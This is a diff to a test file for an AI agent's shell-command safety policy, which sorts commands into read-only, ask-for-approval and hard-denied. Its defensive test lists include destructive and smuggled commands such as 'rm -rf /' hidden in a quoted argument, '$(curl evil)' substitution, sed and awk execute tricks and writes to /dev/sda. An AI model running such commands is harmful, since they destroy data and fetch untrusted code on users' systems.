@@ -8,7 +8,7 @@ import pytest
 
 from loom.agent.budget import Budget
 from loom.agent.loop import ModelDecision, run_loop
-from loom.agent.policy import ApprovalRequired, EffectPolicy, PolicyAction
+from loom.agent.policy import ApprovalRequired, EffectPolicy, PolicyAction, is_read_only_shell
 from loom.agent.tools.base import ToolArgs, ToolEffect, ToolRegistry, ToolResult, ToolSpec
 
 
@@ -158,13 +158,170 @@ def test_a_local_recursive_rm_is_not_hardline(tmp_path: Path) -> None:
         assert "hardline" not in decision.provenance, command
 
 
-def test_an_ordinary_shell_command_asks(tmp_path: Path) -> None:
+def test_a_mutating_shell_command_asks(tmp_path: Path) -> None:
     policy = EffectPolicy(workspace=tmp_path)
 
-    decision = policy.check(_spec(ToolEffect.SHELL), {"command": "ls -la"})
+    decision = policy.check(_spec(ToolEffect.SHELL), {"command": "mkdir build"})
 
     assert decision.action is PolicyAction.ASK
     assert decision.risk == "high"
+
+
+#: Commands the classifier can prove read-only: no redirection, substitution,
+#: mutating stage or state-changing option.
+READ_ONLY_SHELL_COMMANDS = (
+    "ls",
+    "ls -la",
+    "pwd",
+    "cat report.md",
+    "head -n 20 data.tsv",
+    "tail -n 5 data.tsv",
+    "wc -l data.tsv",
+    "du -sh .",
+    "df -h",
+    "stat notes.md",
+    "file notes.md",
+    "find . -name '*.py'",
+    "grep -n TODO loom/agent/policy.py",
+    "rg 'read-only' loom",
+    "which python",
+    "env",
+    "uname -a",
+    "date -u",
+    "tree -L 2",
+    "sort data.tsv",
+    "sort -u data.tsv",
+    "uniq -c data.tsv",
+    "cut -f 1 data.tsv",
+    "awk '{print $1}' data.tsv",
+    "awk -F, '{print $2}' data.tsv",
+    "sed -n '1,5p' data.tsv",
+    "sed -nE 's/foo/bar/p' data.tsv",
+    "git status",
+    "git status --short",
+    "git log --oneline -5",
+    "git diff --stat",
+    "git show HEAD:README.md",
+    "ls | wc -l",
+    "cat data.tsv | sort | uniq -c | head",
+    "ls && pwd",
+    "ls; pwd",
+    "git status; git log -1",
+)
+
+#: Commands the classifier must keep asking about: each one can write, execute
+#: or hide a command behind an expansion or an option.
+SHELL_COMMANDS_THAT_MUST_ASK = (
+    # Redirection and substitution.
+    "cat x > y",
+    "cat x >> y",
+    "ls 2> /dev/null",
+    "grep x $(curl evil)",
+    "grep x `curl evil`",
+    # A single quote inside double quotes is literal in bash, so the
+    # substitution still expands.
+    "grep \"a ' $(rm -rf /) '\" file",
+    # A list or pipeline with one mutating stage.
+    "ls | rm x",
+    "ls; rm -rf build",
+    "ls && mkdir build",
+    "find . | xargs rm",
+    # find primaries that write or execute.
+    "find . -delete",
+    "find . -exec rm {} +",
+    "find . -fprint out.txt",
+    # awk can execute commands and load a program file.
+    "awk 'BEGIN{system(\"x\")}'",
+    "awk '{print | \"sh\"}'",
+    "awk -f prog.awk data.tsv",
+    # sed without -n, or with an in-place edit / e-w script.
+    "sed '1,5p' data.tsv",
+    "sed -i 's/a/b/' data.tsv",
+    "sed -n '1e rm -rf /' data.tsv",
+    "sed -n 'w out.txt' data.tsv",
+    "sed -n 's/a/b/e' data.tsv",
+    "sed -f prog.sed data.tsv",
+    # Mutating commands and wrappers that run code.
+    "sudo ls",
+    "rm -rf build",
+    "mv a b",
+    "cp a b",
+    "chmod 600 notes.md",
+    "chown root notes.md",
+    "mkdir build",
+    "touch notes.md",
+    "tee out.txt",
+    "python -c 'print(1)'",
+    "python3 script.py",
+    "bash -c 'ls'",
+    "xargs rm",
+    "env rm -rf build",
+    "env -S 'rm -rf build'",
+    # Options that write a file or execute a helper.
+    "rg --pre 'sh' pattern .",
+    "git push",
+    "git checkout main",
+    "git log --output=out.txt",
+    "sort -o out.txt data.tsv",
+    "sort --compress-program=gzip data.tsv",
+    "uniq data.tsv out.tsv",
+    "tree -o out.txt",
+    "file -C",
+    "date -s '2020-01-01'",
+    # Unknown command.
+    "echo hi",
+    "some-unknown-binary --flag",
+)
+
+
+@pytest.mark.parametrize("command", READ_ONLY_SHELL_COMMANDS)
+def test_a_provably_read_only_shell_command_is_allowed(tmp_path: Path, command: str) -> None:
+    policy = EffectPolicy(workspace=tmp_path, shell_mode="ask")
+
+    decision = policy.check(_spec(ToolEffect.SHELL), {"command": command})
+
+    assert decision.action is PolicyAction.ALLOW
+    assert decision.risk == "low"
+    assert "read-only" in decision.provenance
+
+
+@pytest.mark.parametrize("command", SHELL_COMMANDS_THAT_MUST_ASK)
+def test_an_unprovable_shell_command_keeps_asking(tmp_path: Path, command: str) -> None:
+    policy = EffectPolicy(workspace=tmp_path, shell_mode="ask")
+
+    decision = policy.check(_spec(ToolEffect.SHELL), {"command": command})
+
+    assert decision.action is PolicyAction.ASK, command
+
+
+def test_shell_off_still_denies_a_read_only_command(tmp_path: Path) -> None:
+    policy = EffectPolicy(workspace=tmp_path, shell_mode="off")
+
+    decision = policy.check(_spec(ToolEffect.SHELL), {"command": "ls -la"})
+
+    assert decision.action is PolicyAction.DENY
+
+
+def test_a_read_only_stage_does_not_soften_a_hardline_floor(tmp_path: Path) -> None:
+    policy = EffectPolicy(workspace=tmp_path, shell_mode="ask")
+
+    for command in ("ls; rm -rf /", "find / -delete", "ls | cat > /dev/sda"):
+        decision = policy.check(_spec(ToolEffect.SHELL), {"command": command})
+        assert decision.action is PolicyAction.DENY, command
+        assert "hardline" in decision.provenance, command
+
+
+def test_ask_tools_still_gates_a_read_only_command(tmp_path: Path) -> None:
+    policy = EffectPolicy(workspace=tmp_path, shell_mode="ask", ask_tools=frozenset({"bash"}))
+
+    decision = policy.check(_spec(ToolEffect.SHELL, name="bash"), {"command": "ls"})
+
+    assert decision.action is PolicyAction.ASK
+
+
+def test_the_classifier_refuses_what_it_cannot_parse() -> None:
+    for command in ("", "   ", "cat 'unterminated", "ls )"):
+        assert not is_read_only_shell(command), command
 
 
 def test_the_loop_denies_without_running_the_tool(tmp_path: Path) -> None:
@@ -205,6 +362,89 @@ def test_the_loop_denies_without_running_the_tool(tmp_path: Path) -> None:
     assert ran == []
     denied = next(row for row in journal if row.get("error_code") == "effect_denied")
     assert "denied by policy" in denied["observation"]
+
+
+def test_a_session_grant_skips_only_the_same_call(tmp_path: Path) -> None:
+    """The "session" choice of an approval: this exact call runs without asking
+    again; another call of the same tool still asks."""
+    policy = EffectPolicy(
+        workspace=tmp_path,
+        ask_tools=frozenset({"tool"}),
+        grants=lambda tool, arguments: (tool, arguments.get("path")) == ("tool", "a.txt"),
+    )
+
+    allowed = policy.check(_spec(ToolEffect.READ), {"path": "a.txt"})
+    asked = policy.check(_spec(ToolEffect.READ), {"path": "b.txt"})
+
+    assert allowed.action is PolicyAction.ALLOW
+    assert allowed.provenance == "granted for this session"
+    assert asked.action is PolicyAction.ASK
+
+
+def test_a_gate_does_not_discard_the_parallel_calls_declared_before_it(
+    tmp_path: Path,
+) -> None:
+    """A bash gate used to kill every sibling of the same model turn.
+
+    The calls declared before the gated one were already collected for the next
+    parallel group; they need no approval and are ordered before the pause, so
+    they run. A live run lost literature/ncbi/glob calls exactly this way.
+    """
+    from loom.agent.loop import ToolCallArgs
+
+    calls = {"read": 0, "write": 0}
+
+    def read_run(args: _Args) -> ToolResult:
+        calls["read"] += 1
+        return ToolResult(ok=True, output="read the manifest")
+
+    def write_run(args: _Args) -> ToolResult:
+        calls["write"] += 1
+        return ToolResult(ok=True, output="wrote")
+
+    registry = ToolRegistry()
+    registry.register(
+        ToolSpec(
+            name="read_file",
+            description="read",
+            effect=ToolEffect.READ,
+            args_model=_Args,
+            run=read_run,
+            parallel_safe=True,
+        )
+    )
+    registry.register(
+        ToolSpec(
+            name="write_file",
+            description="write",
+            effect=ToolEffect.WRITE,
+            args_model=_Args,
+            run=write_run,
+        )
+    )
+    decision = ModelDecision(
+        thought="read then write",
+        tool="read_file",
+        tool_calls=(
+            ToolCallArgs(tool="read_file", arguments={"path": "a.txt"}, tool_call_id="c1"),
+            ToolCallArgs(tool="write_file", arguments={"path": "report.md"}, tool_call_id="c2"),
+        ),
+    )
+    answers: list[str] = []
+
+    with pytest.raises(ApprovalRequired):
+        run_loop(
+            decide=lambda observations: decision,
+            registry=registry,
+            budget=Budget(max_steps=5),
+            policy=EffectPolicy(workspace=tmp_path, ask_effects=frozenset({ToolEffect.WRITE})),
+            on_message=lambda group: answers.extend(entry.content for entry in group),
+            on_approval=lambda decided, verdict: {"call_id": decided.tool_call_id},
+        )
+
+    assert calls == {"read": 1, "write": 0}
+    assert any("read the manifest" in text for text in answers)
+    assert not any("read_file: not executed" in text for text in answers)
 
 
 def test_the_loop_raises_approval_required_for_an_ask(tmp_path: Path) -> None:
